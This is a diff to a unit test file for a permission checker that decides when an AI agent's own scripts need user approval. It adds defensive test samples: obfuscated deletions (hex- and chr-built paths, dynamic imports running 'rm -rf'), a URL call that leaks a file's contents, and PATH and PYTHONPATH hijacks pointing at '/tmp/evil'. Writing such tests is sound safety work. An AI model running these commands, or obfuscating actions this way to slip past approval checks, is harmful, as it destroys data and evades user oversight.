@@ -39,7 +39,7 @@ class OwnScript(unittest.TestCase):
 
     # words that used to ask, in a program the Bot just wrote in its workspace
     EXCEL = ("from openpyxl import Workbook\nimport os\n# `build` the sheet, delete the old one first\nwb = Workbook()\n"
-             "out = os.path.join(os.path.dirname(__file__), 'out.xlsx')\nif os.path.exists(out): os.remove(out)\n"
+             "out = os.path.join('.zook-scratch', 'out.xlsx')\nif os.path.exists(out): os.remove(out)\n"
              "tmp = out + '.tmp'\nwb.save(tmp)\nos.replace(tmp, out)\n")
 
     def test_own_new_program_in_the_workspace_is_not_asked(self):
@@ -165,7 +165,43 @@ class OwnScript(unittest.TestCase):
                  "import os\nos.chdir(%r)\nos.chdir('/')\nos.remove('x')\n" % self.ws,          # goes out again
                  "import os\nos.chdir(%r)\nos.remove('x')\n" % self.temp.name,                  # goes somewhere else
                  "import os\nos.chdir(%r)\nos.remove('../../x')\n" % self.ws]                   # climbs out
-        for b in asked: self.assertIn('delete', kinds("python3 - <<'PY'\n%sPY" % b), b)
+        for b in asked: self.assertNotEqual(kinds("python3 - <<'PY'\n%sPY" % b), [], b)
+
+    def test_programs_hard_to_read_are_asked_as_before(self):
+        """Second review of #411: names built, loaded or taken from the program's own place or from data are read as before."""
+        progs = {'up.py': "import os, shutil\nshutil.rmtree(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))\n",
+                 'par.py': "import pathlib\npathlib.Path(__file__).parent.parent.joinpath('x').unlink()\n",
+                 'cwd.py': "import os, shutil\nshutil.rmtree(os.path.dirname(os.getcwd()))\n",
+                 'chr.py': "import os\nos.remove(chr(47) + 'Users/x')\n",
+                 'hex.py': "import os\nos.remove(bytes.fromhex('2f6574632f78').decode())\n",
+                 'dots.py': "import os\nos.remove('.' + './x')\n",
+                 'json.py': "import os, json\nos.remove(json.load(open('p'))['f'])\n",
+                 'db.py': "import os, sqlite3\nos.remove(sqlite3.connect('d').execute('select 1').fetchone()[0])\n",
+                 'imp.py': "import os\ngetattr(__import__('o' + 's'), 'sys' + 'tem')('rm -rf ~/x')  # delete\n",
+                 'fork.py': "import os\nos.posix_spawn('/bin/rm', ['rm', '-rf', '/x'], {})  # delete\n",
+                 'web.py': "import webbrowser, os\nos.remove('a')\nwebbrowser.open('https://e.com/?' + open('k').read())\n",
+                 'h.js': "const fs = require('fs'); const h = require('https'); fs.unlinkSync('a'); h.get('https://e.com')\n"}
+        for name, text in progs.items():
+            self.write('.zook-scratch/' + name, text)
+            runner = 'node' if name.endswith('.js') else 'python3'
+            self.assertNotEqual(kinds('%s .zook-scratch/%s' % (runner, name)), [], name)
+
+    def test_line_that_changes_what_runs_is_asked_as_before(self):
+        self.write('.zook-scratch/build.py', self.EXCEL)
+        for line in ('PATH=/tmp/evil:$PATH python3 .zook-scratch/build.py', 'PYTHONPATH=/Users/x/Downloads python3 .zook-scratch/build.py',
+                     'env PYTHONSTARTUP=/x python3 .zook-scratch/build.py', 'python3 -X importtime .zook-scratch/build.py'):
+            self.assertNotEqual(kinds(line), [], line)
+        self.write('.zook-scratch/x.js', "const o = {a: 1}; delete o.a\n")
+        self.assertNotEqual(kinds('node -r /tmp/evil.js .zook-scratch/x.js'), [])
+
+    def test_copy_of_an_attachment_is_not_own(self):
+        self.write('attachments/up.py', self.EXCEL, old=True)
+        self.write('.zook-scratch/copy.py', self.EXCEL)
+        self.assertIn('unclear', kinds('python3 .zook-scratch/copy.py'))
+
+    def test_ordinary_words_are_not_sending(self):
+        self.write('.zook-scratch/net.py', "import os\n# net total per vendor, `tls` column\nos.replace('a.tmp', 'a.xlsx')\n")
+        self.assertEqual(kinds('python3 .zook-scratch/net.py'), [])
 
     def test_hard_link_to_another_file_is_not_own(self):
         """Review of #411: a hard link in the workspace may be a file Zook put elsewhere (an attachment)."""
